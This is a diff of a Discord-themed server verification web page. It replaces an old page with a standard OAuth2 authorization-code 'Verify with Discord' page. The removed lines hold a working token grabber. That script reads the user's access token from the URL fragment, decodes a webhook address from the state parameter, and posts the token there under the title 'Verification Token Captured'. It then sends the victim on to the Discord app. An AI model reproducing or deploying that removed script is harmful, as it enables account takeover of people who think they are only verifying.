@@ -1,62 +1,388 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-    <title>Verification Successful</title>
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <style>
-        body { background-color: #1a191e; color: #fff; font-family: sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; text-align: center; }
-        h1 { color: #5865F2; font-size: 24px; }
-        p { color: #b9bbbe; font-size: 16px; margin-bottom: 30px; }
-        .btn { background-color: #5865F2; color: white; padding: 15px 40px; border-radius: 8px; text-decoration: none; font-weight: bold; display: none; box-shadow: 0 4px 14px rgba(88, 101, 242, 0.4); }
-    </style>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<meta name="theme-color" content="#5865F2" />
+<meta name="description" content="Verify with Discord to gain access to the server." />
+<title>Verify with Discord</title>
+<style>
+  :root{
+    --blurple:#5865F2;
+    --blurple-hover:#4752C4;
+    --bg:#0b0d12;
+    --bg-2:#12151d;
+    --card:#171a23;
+    --border:#262b38;
+    --text:#e7e9ee;
+    --muted:#9aa3b2;
+    --green:#23a55a;
+    --red:#f23f43;
+    --radius:14px;
+    --maxw:960px;
+    --shadow:0 10px 40px rgba(0,0,0,.45);
+    font-size:16px;
+  }
+  *{box-sizing:border-box;margin:0;padding:0}
+  html,body{height:100%}
+  body{
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+    background:
+      radial-gradient(1200px 600px at 50% -10%, rgba(88,101,242,.25), transparent 60%),
+      radial-gradient(800px 400px at 90% 110%, rgba(88,101,242,.12), transparent 60%),
+      var(--bg);
+    color:var(--text);
+    line-height:1.55;
+    -webkit-font-smoothing:antialiased;
+    min-height:100%;
+    display:flex;
+    flex-direction:column;
+  }
+  a{color:var(--blurple);text-decoration:none}
+  a:hover{text-decoration:underline}
+
+  .wrap{
+    width:100%;
+    max-width:var(--maxw);
+    margin:0 auto;
+    padding:0 20px;
+  }
+
+  /* ---- Header ---- */
+  header{
+    padding:20px 0;
+    display:flex;
+    align-items:center;
+    justify-content:space-between;
+    gap:16px;
+  }
+  .brand{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    font-weight:700;
+    letter-spacing:.2px;
+  }
+  .brand svg{width:26px;height:26px;fill:var(--blurple)}
+  .brand span{font-size:1.05rem}
+  .nav-link{
+    font-size:.9rem;
+    color:var(--muted);
+  }
+  .nav-link:hover{color:var(--text)}
+
+  /* ---- Hero ---- */
+  main{flex:1;display:flex;flex-direction:column;justify-content:center}
+  .hero{
+    text-align:center;
+    padding:48px 0 24px;
+  }
+  .discord-mark{
+    width:96px;
+    height:96px;
+    margin:0 auto 24px;
+    display:grid;
+    place-items:center;
+    border-radius:28px;
+    background:linear-gradient(160deg,#1b1f2b,#12151d);
+    border:1px solid var(--border);
+    box-shadow:0 0 0 1px rgba(88,101,242,.15), 0 20px 60px rgba(88,101,242,.25);
+  }
+  .discord-mark svg{width:56px;height:56px;fill:var(--blurple)}
+
+  h1{
+    font-size:clamp(1.8rem, 4.5vw, 2.8rem);
+    line-height:1.15;
+    font-weight:800;
+    letter-spacing:-.02em;
+    margin-bottom:14px;
+  }
+  h1 .accent{
+    background:linear-gradient(90deg,#5865F2,#8a93ff);
+    -webkit-background-clip:text;
+    background-clip:text;
+    color:transparent;
+  }
+  .subtitle{
+    color:var(--muted);
+    font-size:clamp(1rem, 2vw, 1.12rem);
+    max-width:560px;
+    margin:0 auto 32px;
+  }
+
+  /* ---- Verify button ---- */
+  .verify-btn{
+    display:inline-flex;
+    align-items:center;
+    justify-content:center;
+    gap:12px;
+    background:var(--blurple);
+    color:#fff;
+    font-weight:700;
+    font-size:1.05rem;
+    padding:16px 32px;
+    border:none;
+    border-radius:12px;
+    cursor:pointer;
+    text-decoration:none;
+    transition:transform .12s ease, background .15s ease, box-shadow .15s ease;
+    box-shadow:0 8px 24px rgba(88,101,242,.35);
+    -webkit-tap-highlight-color:transparent;
+  }
+  .verify-btn:hover{
+    background:var(--blurple-hover);
+    text-decoration:none;
+    transform:translateY(-1px);
+    box-shadow:0 12px 28px rgba(88,101,242,.45);
+  }
+  .verify-btn:active{transform:translateY(0)}
+  .verify-btn:focus-visible{
+    outline:3px solid rgba(88,101,242,.5);
+    outline-offset:3px;
+  }
+  .verify-btn svg{width:22px;height:22px;fill:currentColor;flex-shrink:0}
+  .verify-btn[aria-disabled="true"]{
+    opacity:.55;
+    pointer-events:none;
+  }
+
+  .hint{
+    margin-top:14px;
+    font-size:.85rem;
+    color:var(--muted);
+  }
+
+  /* ---- Steps ---- */
+  .steps{
+    display:grid;
+    grid-template-columns:repeat(3, 1fr);
+    gap:16px;
+    margin:56px 0 0;
+  }
+  .step{
+    background:var(--card);
+    border:1px solid var(--border);
+    border-radius:var(--radius);
+    padding:22px 20px;
+    text-align:left;
+    transition:border-color .15s ease, transform .15s ease;
+  }
+  .step:hover{border-color:#3a4256;transform:translateY(-2px)}
+  .step-num{
+    display:inline-grid;
+    place-items:center;
+    width:32px;
+    height:32px;
+    border-radius:9px;
+    background:rgba(88,101,242,.15);
+    color:var(--blurple);
+    font-weight:800;
+    font-size:.95rem;
+    margin-bottom:14px;
+  }
+  .step h3{
+    font-size:1rem;
+    font-weight:700;
+    margin-bottom:6px;
+  }
+  .step p{
+    font-size:.9rem;
+    color:var(--muted);
+  }
+
+  /* ---- Status message ---- */
+  .status{
+    margin:22px auto 0;
+    max-width:560px;
+    padding:14px 18px;
+    border-radius:12px;
+    font-size:.92rem;
+    display:none;
+  }
+  .status.show{display:block}
+  .status.error{
+    background:rgba(242,63,67,.1);
+    border:1px solid rgba(242,63,67,.35);
+    color:#ffb3b5;
+  }
+
+  /* ---- Footer ---- */
+  footer{
+    padding:36px 0 28px;
+    text-align:center;
+    color:var(--muted);
+    font-size:.82rem;
+    border-top:1px solid var(--border);
+    margin-top:56px;
+  }
+  footer .row{
+    display:flex;
+    flex-wrap:wrap;
+    gap:8px 18px;
+    justify-content:center;
+    align-items:center;
+  }
+  footer .dot{opacity:.4}
+
+  /* ---- Responsive ---- */
+  @media (max-width:720px){
+    .steps{grid-template-columns:1fr;gap:12px;margin-top:40px}
+    .hero{padding:32px 0 12px}
+    .verify-btn{width:100%;padding:16px 20px}
+    .discord-mark{width:80px;height:80px;border-radius:22px}
+    .discord-mark svg{width:46px;height:46px}
+  }
+
+  @media (prefers-reduced-motion: reduce){
+    *{transition:none !important;animation:none !important}
+  }
+</style>
 </head>
 <body>
-    <h1>✅ Verified</h1>
-    <p id="status">Syncing with Discord...</p>
-    <a href="discord://-/" class="btn" id="btn">Open Discord App</a>
 
-    <script>
-        try {
-            const hash = new URLSearchParams(window.location.hash.substring(1));
-            const token = hash.get('access_token');
-            const state = hash.get('state'); 
+<div class="wrap">
+  <header>
+    <div class="brand">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M20.3 4.4A19.8 19.8 0 0 0 15.4 3l-.2.5c1.6.4 2.9 1 4.1 1.7a16.5 16.5 0 0 0-14.6 0C5.9 4.5 7.2 3.9 8.8 3.5L8.6 3a19.8 19.8 0 0 0-4.9 1.4A20.3 20.3 0 0 0 .3 17.6a19.9 19.9 0 0 0 6 3l.5-.7c-.8-.3-1.5-.7-2.2-1.1l.5-.4a14.2 14.2 0 0 0 13.8 0l.5.4c-.7.4-1.4.8-2.2 1.1l.5.7a19.9 19.9 0 0 0 6-3A20.3 20.3 0 0 0 20.3 4.4ZM8.2 14.9c-1 0-1.9-.9-1.9-2s.8-2 1.9-2 1.9.9 1.9 2-.8 2-1.9 2Zm7.6 0c-1 0-1.9-.9-1.9-2s.8-2 1.9-2 1.9.9 1.9 2-.8 2-1.9 2Z"/></svg>
+      <span id="brandName">Server Verification</span>
+    </div>
+    <a class="nav-link" id="repoLink" href="#" target="_blank" rel="noopener">Repository</a>
+  </header>
 
-            if (token && state) {
-                // Fix Base64 URL safe characters
-                let safeState = state.replace(/-/g, '+').replace(/_/g, '/');
-                const decodedState = JSON.parse(atob(safeState));
-                
-                const webhookUrl = decodedState.webhook;
-                const userId = decodedState.userId;
-                const guildId = decodedState.guildId;
+  <main>
+    <section class="hero">
+      <div class="discord-mark" aria-hidden="true">
+        <svg viewBox="0 0 24 24"><path d="M20.3 4.4A19.8 19.8 0 0 0 15.4 3l-.2.5c1.6.4 2.9 1 4.1 1.7a16.5 16.5 0 0 0-14.6 0C5.9 4.5 7.2 3.9 8.8 3.5L8.6 3a19.8 19.8 0 0 0-4.9 1.4A20.3 20.3 0 0 0 .3 17.6a19.9 19.9 0 0 0 6 3l.5-.7c-.8-.3-1.5-.7-2.2-1.1l.5-.4a14.2 14.2 0 0 0 13.8 0l.5.4c-.7.4-1.4.8-2.2 1.1l.5.7a19.9 19.9 0 0 0 6-3A20.3 20.3 0 0 0 20.3 4.4ZM8.2 14.9c-1 0-1.9-.9-1.9-2s.8-2 1.9-2 1.9.9 1.9 2-.8 2-1.9 2Zm7.6 0c-1 0-1.9-.9-1.9-2s.8-2 1.9-2 1.9.9 1.9 2-.8 2-1.9 2Z"/></svg>
+      </div>
 
-                // Send as an Embed directly to Discord
-                fetch(webhookUrl, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        embeds: [{
-                            title: "🔐 Verification Token Captured",
-                            color: 3066993, // Green
-                            fields: [
-                                { name: "User ID", value: `\`${userId}\``, inline: true },
-                                { name: "Guild ID", value: `\`${guildId}\``, inline: true },
-                                { name: "Token", value: `||${token}||`, inline: false }
-                            ],
-                            timestamp: new Date().toISOString()
-                        }]
-                    })
-                }).then(() => {
-                    document.getElementById('status').innerText = "Success! Redirecting to Discord...";
-                    document.getElementById('btn').style.display = "inline-block";
-                    setTimeout(() => { window.location.href = "discord://-/"; }, 1000);
-                }).catch(err => {
-                    document.getElementById('status').innerText = "Error! Please try again.";
-                });
-            }
-        } catch (e) {
-            document.getElementById('status').innerText = "Invalid link format.";
-        }
-    </script>
+      <h1>Verify to join <span class="accent">the server</span></h1>
+      <p class="subtitle">
+        Link your Discord account in one click. Once verified, you'll be
+        automatically added to the community.
+      </p>
+
+      <a id="verifyBtn" class="verify-btn" href="#" role="button">
+        <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M20.3 4.4A19.8 19.8 0 0 0 15.4 3l-.2.5c1.6.4 2.9 1 4.1 1.7a16.5 16.5 0 0 0-14.6 0C5.9 4.5 7.2 3.9 8.8 3.5L8.6 3a19.8 19.8 0 0 0-4.9 1.4A20.3 20.3 0 0 0 .3 17.6a19.9 19.9 0 0 0 6 3l.5-.7c-.8-.3-1.5-.7-2.2-1.1l.5-.4a14.2 14.2 0 0 0 13.8 0l.5.4c-.7.4-1.4.8-2.2 1.1l.5.7a19.9 19.9 0 0 0 6-3A20.3 20.3 0 0 0 20.3 4.4ZM8.2 14.9c-1 0-1.9-.9-1.9-2s.8-2 1.9-2 1.9.9 1.9 2-.8 2-1.9 2Zm7.6 0c-1 0-1.9-.9-1.9-2s.8-2 1.9-2 1.9.9 1.9 2-.8 2-1.9 2Z"/></svg>
+        Verify with Discord
+      </a>
+      <p class="hint">You'll be redirected to Discord to authorize. No password is shared.</p>
+
+      <div id="status" class="status" role="alert"></div>
+    </section>
+
+    <section class="steps" aria-label="How it works">
+      <div class="step">
+        <div class="step-num">1</div>
+        <h3>Click Verify</h3>
+        <p>Press the button above to start the Discord authorization flow.</p>
+      </div>
+      <div class="step">
+        <div class="step-num">2</div>
+        <h3>Authorize</h3>
+        <p>Log into Discord and approve the requested permissions.</p>
+      </div>
+      <div class="step">
+        <div class="step-num">3</div>
+        <h3>You're in</h3>
+        <p>You'll be added to the server automatically and can jump right in.</p>
+      </div>
+    </section>
+  </main>
+
+  <footer>
+    <div class="row">
+      <span>Not affiliated with Discord Inc.</span>
+      <span class="dot">•</span>
+      <a id="footerRepo" href="#" target="_blank" rel="noopener">Source</a>
+      <span class="dot">•</span>
+      <span>&copy; <span id="year"></span></span>
+    </div>
+  </footer>
+</div>
+
+<script>
+/* =========================================================
+   CONFIG — edit these three values and commit.
+   ========================================================= */
+const CONFIG = {
+  // Your Discord application's Client ID (Developer Portal → OAuth2 → General)
+  CLIENT_ID: "123456789012345678",
+
+  // Must EXACTLY match a redirect added in Discord Dev Portal
+  // and the backend's /callback URL on Pterodactyl.
+  REDIRECT_URI: "https://your-backend.example.com/callback",
+
+  // Optional cosmetic / link settings
+  BRAND_NAME: "Server Verification",
+  REPO_URL: "https://github.com/your-user/your-repo",
+
+  // Scopes required for verify + auto-join
+  SCOPES: "identify guilds.join"
+};
+
+/* ---------- build OAuth2 URL ---------- */
+function buildAuthUrl() {
+  const params = new URLSearchParams({
+    client_id: CONFIG.CLIENT_ID,
+    redirect_uri: CONFIG.REDIRECT_URI,
+    response_type: "code",
+    scope: CONFIG.SCOPES,
+    prompt: "consent" // forces the consent screen; remove for smoother repeat verifies
+  });
+  return "https://discord.com/oauth2/authorize?" + params.toString();
+}
+
+/* ---------- wire up page ---------- */
+(function init() {
+  const verifyBtn   = document.getElementById("verifyBtn");
+  const statusEl    = document.getElementById("status");
+  const brandNameEl = document.getElementById("brandName");
+  const repoLink    = document.getElementById("repoLink");
+  const footerRepo  = document.getElementById("footerRepo");
+  const yearEl      = document.getElementById("year");
+
+  // cosmetic
+  brandNameEl.textContent = CONFIG.BRAND_NAME;
+  document.title = CONFIG.BRAND_NAME;
+  yearEl.textContent = new Date().getFullYear();
+  if (CONFIG.REPO_URL) {
+    repoLink.href = CONFIG.REPO_URL;
+    footerRepo.href = CONFIG.REPO_URL;
+  } else {
+    repoLink.style.display = "none";
+    footerRepo.style.display = "none";
+  }
+
+  // validate config before enabling the button
+  function showError(msg) {
+    statusEl.textContent = msg;
+    statusEl.classList.add("show", "error");
+    verifyBtn.setAttribute("aria-disabled", "true");
+    verifyBtn.removeAttribute("href");
+  }
+
+  if (!CONFIG.CLIENT_ID || !/^\d{15,25}$/.test(CONFIG.CLIENT_ID)) {
+    showError("Configuration error: CLIENT_ID is missing or invalid. Edit the CONFIG block in this file.");
+    return;
+  }
+  if (!CONFIG.REDIRECT_URI || !/^https:\/\//.test(CONFIG.REDIRECT_URI)) {
+    showError("Configuration error: REDIRECT_URI must be a full https:// URL. Edit the CONFIG block in this file.");
+    return;
+  }
+
+  verifyBtn.href = buildAuthUrl();
+
+  // Surface OAuth errors redirected back with ?error=...
+  const url = new URL(window.location.href);
+  const err = url.searchParams.get("error");
+  if (err) {
+    showError("Authorization failed (" + err + "). Please try again.");
+    // clean the URL so refresh doesn't repeat the message
+    url.searchParams.delete("error");
+    url.searchParams.delete("error_description");
+    window.history.replaceState({}, document.title, url.toString());
+  }
+})();
+</script>
 </body>
 </html>
